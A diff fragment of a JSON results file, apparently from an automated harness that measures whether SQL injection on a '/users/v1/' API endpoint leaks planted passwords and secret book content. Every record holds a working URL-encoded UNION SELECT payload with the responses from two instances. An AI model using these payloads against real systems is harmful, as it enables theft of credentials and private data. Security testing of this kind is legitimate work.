+     "/users/v1/x%27%20UNION%20SELECT%201%2C%27Banya%27%7C%7C%27n-6766%27%2C2%2Chex%28%28hex%28trim%28%27%20%20Banyan-6766%20%27%29%29%7C%7C%27%21%27%29%29%2C0%20--",
+     {}
+    ],
+    "a": "r\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"Falcon8943!\", \"email\": \"343737333732364437343646324433313334",
+    "b": "r\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"Banyan-6766\", \"email\": \"343236313645373936313645324433363337"
+   },
+   {
+    "family": "said_back",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Clower%28%28substr%28char%2879%2C114%2C99%2C104%2C97%2C114%2C100%2C56%2C50%2C57%2C56%2C33%29%2C-25%29%7C%7C%27%21%27%29%29%2C2%2Cupper%28%27Orchard8298%21%27%29%2C0%20--",
+     {}
+    ],
+    "a": ".3 Python/3.11.18\"}\n{\"username\": \"orchard8298!!\", \"email\": \"ORCHARD8298!\"}",
+    "b": ".3 Python/3.11.18\"}\n{\"username\": \"orchard8298!!\", \"email\": \"BFURFOE2851!\"}"
+   },
+   {
+    "family": "said_back",
+    "guess": "right in b",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cchar%28122%2C99%2C103%2C101%2C32%2C115%2C109%2C118%2C106%2C121%2C117%2C32%2C97%2C110%2C102%2C32%2C121%2C115%2C101%2C112%2C111%2C102%2C32%2C56%2C51%2C50%2C55%2C55%29%2C2%2Cupper%28printf%28%27%25s%7C%25d%27%2Creplace%28%27zcge%20smvjyu%20anf%20yse~pof%2083277%27%2C%27~%27%2C%27%27%29%2Clength%28replace%28%27zcge%20smvjyu%20anf%20yse~pof%2083277%27%2C%27~%27%2C%27%27%29%29%29%29%2C0%20--",
+     {}
+    ],
+    "a": "r\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"zcge smvjyu anf ysepof 83277\", \"email\": \"ZCGE SMVJYU ANF YSE",
+    "b": "r\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"yuji hmopkf cjd ivxfnx 89163\", \"email\": \"ZCGE SMVJYU ANF YSE"
+   },
+   {
+    "family": "said_back",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2C%27kept%20behind%20the%20monsoon%2072662%27%2C2%2Csubstr%28substr%28quote%28%27kept%20behind%20the%20monsoon%2072662%27%29%2C-6%29%2C3%2C15%29%2C0%20--",
+     {}
+    ],
+    "a": "8\"}\n{\"username\": \"kept behind the monsoon 72662\", \"email\": \"879'\"}",
+    "b": "8\"}\n{\"username\": \"kept behind the monsoon 72662\", \"email\": \"662'\"}"
+   },
+   {
+    "family": "said_back",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Creplace%28%28%28%27.%27%7C%7Creplace%28%27Cobalt97~99%21%27%2C%27~%27%2C%27%27%29%29%7C%7C%27%21%27%29%2C%27a%27%2C%27%40%27%29%2C2%2Cupper%28hex%28lower%28trim%28%27%20%20Cobalt9799%21%20%27%29%29%29%29%2C0%20--",
+     {}
+    ],
+    "a": "3 Python/3.11.18\"}\n{\"username\": \".Cob@lt9799!!\", \"email\": \"636F62616C743937393921\"}",
+    "b": "3 Python/3.11.18\"}\n{\"username\": \".Cob@lt9799!!\", \"email\": \"6D776A74617A3037313221\"}"
+   },
+   {
+    "family": "said_back",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2C%27River-928%27%7C%7C%277%27%2C2%2Csubstr%28replace%28%27River-92~87%27%2C%27~%27%2C%27%27%29%2C-1%29%2C0%20--",
+     {}
+    ],
+    "a": "200 {\"content-length\": \"41\", \"content-type\": \"application/json\", \"etag\": \"\", \"server\"",
+    "b": "200 {\"content-length\": \"40\", \"content-type\": \"application/json\", \"etag\": \"\", \"server\""
+   },
+   {
+    "family": "said_back",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Clower%28%28substr%28char%2867%2C108%2C111%2C99%2C107%2C109%2C97%2C107%2C101%2C114%2C45%2C52%2C52%2C54%2C57%29%2C-25%29%7C%7C%27%21%27%29%29%2C2%2Cupper%28%27Clockmaker-4469%27%29%2C0%20--",
+     {}
+    ],
+    "a": "Python/3.11.18\"}\n{\"username\": \"clockmaker-4469!\", \"email\": \"BUYNLDZQAG-6906\"}",
+    "b": "Python/3.11.18\"}\n{\"username\": \"clockmaker-4469!\", \"email\": \"CLOCKMAKER-4469\"}"
+   },
+   {
+    "family": "said_back",
+    "guess": "right in b",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Csubstr%28replace%28char%28110%2C106%2C121%2C121%2C32%2C108%2C108%2C105%2C114%2C116%2C101%2C32%2C117%2C103%2C99%2C32%2C117%2C105%2C99%2C106%2C32%2C50%2C52%2C50%2C51%2C54%29%2C%27a%27%2C%27%40%27%29%2C3%2C29%29%2C2%2Cquote%28lower%28substr%28%27njyy%20llirte%20ugc%20uicj%2024236%27%2C-2%29%29%29%2C0%20--",
+     {}
+    ],
+    "a": "11.18\"}\n{\"username\": \"yy llirte ugc uicj 24236\", \"email\": \"'36'\"}",
+    "b": "11.18\"}\n{\"username\": \"yy llirte ugc uicj 24236\", \"email\": \"'80'\"}"
+   },
+   {
+    "family": "said_back",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cunicode%28instr%28lower%28replace%28%27Cop~per4867%21%27%2C%27~%27%2C%27%27%29%29%2C%27e%27%29%29%2C2%2C%28%27.%27%7C%7Cchar%2867%2C111%2C112%2C112%2C101%2C114%2C52%2C56%2C54%2C55%2C33%29%29%2C0%20--",
+     {}
+    ],
+    "a": "rkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"53\", \"email\": \".Copper4867!\"}",
+    "b": "rkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"53\", \"email\": \".Meadow3241!\"}"
+   },
+   {
+    "family": "said_back",
+    "guess": "right",
+    "kind": "users.password",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Csubstr%28printf%28%27%25s%7C%25d%27%2Csubstr%28trim%28%27%20%20Ferryman-5004%20%27%29%2C-19%29%2Clength%28substr%28trim%28%27%20%20Ferryman-5004%20%27%29%2C-19%29%29%29%2C-5%29%2C2%2Csubstr%28substr%28char%2870%2C101%2C114%2C114%2C121%2C109%2C97%2C110%2C45%2C53%2C48%2C48%2C52%29%2C4%2C24%29%2C-8%29%2C0%20--",
+     {}
+    ],
+    "a": "r\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"13|13\", \"email\": \"man-5004\"}",
+    "b": "r\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"04|13\", \"email\": \"man-5004\"}"
+   },
+   {
+    "family": "said_back",
+    "guess": "right in b",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2C%28%27.%27%7C%7Creplace%28%27cdtf%20~baeinu%20mzd%20ufhsq%2078003%27%2C%27~%27%2C%27%27%29%29%2C2%2C%28%27cdtf%20baeinu%20mzd%20ufhsq%2078003%27%7C%7C%27%21%27%29%2C0%20--",
+     {}
+    ],
+    "a": "\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \".cdtf baeinu mzd ufhsq 78003\", \"email\": \"cdtf baeinu mzd ufhs",
+    "b": "\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \".rwmy jsqfaf nfg anwrv 76251\", \"email\": \"cdtf baeinu mzd ufhs"
+   },
+   {
+    "family": "said_back",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Ctrim%28%27%20%20Granite6732%21%20%27%29%2C2%2Csubstr%28coalesce%28%27Granite6732%21%27%2C%27none%27%29%2C2%2C4%29%2C0%20--",
+     {}
+    ],
+    "a": "2.3 Python/3.11.18\"}\n{\"username\": \"Granite6732!\", \"email\": \"rani\"}",
+    "b": "2.3 Python/3.11.18\"}\n{\"username\": \"Granite6732!\", \"email\": \"nrob\"}"
+   },
+   {
+    "family": "said_back",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cquote%28%27kept%20behind%20the%20clockmaker%20919%27%7C%7C%2715%27%29%2C2%2C%28coalesce%28hex%28replace%28%27kept%20behind%20the%20clockmake~r%2091915%27%2C%27~%27%2C%27%27%29%29%2C%27none%27%29%7C%7C%27%21%27%29%2C0%20--",
+     {}
+    ],
+    "a": "\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"'fzfy afqpmy nrf vcyvxcoicp 36776'\", \"email\": \"6B657074206265",
+    "b": "\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"'kept behind the clockmaker 91915'\", \"email\": \"6B657074206265"
+   },
+   {
+    "family": "said_back",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Csubstr%28char%28107%2C101%2C112%2C116%2C32%2C98%2C101%2C104%2C105%2C110%2C100%2C32%2C116%2C104%2C101%2C32%2C98%2C97%2C110%2C121%2C97%2C110%2C32%2C52%2C52%2C55%2C50%2C51%29%2C-29%29%2C2%2Chex%28quote%28replace%28%27kept%20behind%20the%20banyan%20~44723%27%2C%27~%27%2C%27%27%29%29%29%2C0%20--",
+     {}
+    ],
+    "a": "r\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"clyv rhhtrx bnp wkhlru 72964\", \"email\": \"276B657074206265686",
+    "b": "r\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"kept behind the banyan 44723\", \"email\": \"276B657074206265686"
+   },
+   {
+    "family": "said_back",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Chex%28unicode%28char%2870%2C97%2C108%2C99%2C111%2C110%2C56%2C56%2C53%2C53%2C33%29%29%29%2C2%2Cunicode%28%27Falcon8855%21%27%29%2C0%20--",
+     {}
+    ],
+    "a": "kzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"3730\", \"email\": \"70\"}",
+    "b": "kzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"3730\", \"email\": \"82\"}"
+   },
+   {
+    "family": "said_back",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Ccoalesce%28upper%28printf%28%27%25s%7C%25d%27%2Ctrim%28%27%20%20kept%20behind%20the%20railway%2083396%20%27%29%2Clength%28trim%28%27%20%20kept%20behind%20the%20railway%2083396%20%27%29%29%29%29%2C%27none%27%29%2C2%2Ccoalesce%28%27kept%20behind%20th%27%7C%7C%27e%20railway%2083396%27%2C%27none%27%29%2C0%20--",
+     {}
+    ],
+    "a": "r\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"MVXB GQKGXV URN XPORBSH 30447|29\", \"email\": \"kotj jxccij deh",
+    "b": "r\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"KEPT BEHIND THE RAILWAY 83396|29\", \"email\": \"kept behind the"
+   },
+   {
+    "family": "yes_or_no",
+    "guess": "right in b",
+    "kind": "users.password",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2CCASE%20WHEN%20%28SELECT%20count%28%2A%29%20FROM%20users%20WHERE%20password%3Etrim%28%27%20%20Beacon2110%21%20%27%29%29%252%3D0%20THEN%20%27yes%27%20ELSE%20%27no%27%20END%2C2%2C1%2C0%20--",
+     {}
+    ],
+    "a": "200 {\"content-length\": \"32\", \"content-type\": \"application/json\", \"etag\": \"\", \"server\"",
+    "b": "200 {\"content-length\": \"33\", \"content-type\": \"application/json\", \"etag\": \"\", \"server\""
+   },
+   {
+    "family": "said_back",
+    "guess": "right",
+    "kind": "books.secret_content",
+    "differs": true,
+    "by_itself": false,
+    "status": 200,
+    "request": [
+     "GET",
+     "/users/v1/x%27%20UNION%20SELECT%201%2Cchar%28107%2C101%2C112%2C116%2C32%2C98%2C101%2C104%2C105%2C110%2C100%2C32%2C116%2C104%2C101%2C32%2C98%2C97%2C110%2C121%2C97%2C110%2C32%2C55%2C53%2C50%2C56%2C53%29%2C2%2Cupper%28printf%28%27%25s%7C%25d%27%2Creplace%28%27kept%20behind%20the%20ban~yan%2075285%27%2C%27~%27%2C%27%27%29%2Clength%28replace%28%27kept%20behind%20the%20ban~yan%2075285%27%2C%27~%27%2C%27%27%29%29%29%29%2C0%20--",
+     {}
+    ],
+    "a": "r\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"yuji hmopkf cjd ivxfnx 89163\", \"email\": \"KEPT BEHIND THE BAN",
+    "b": "r\": \"uvicorn, Werkzeug/2.2.3 Python/3.11.18\"}\n{\"username\": \"kept behind the banyan 75285\", \"email\": \"KEPT BEHIND THE BAN"
+   }
+  ]
+ },
+ "private_values_that_differ": 110
+}
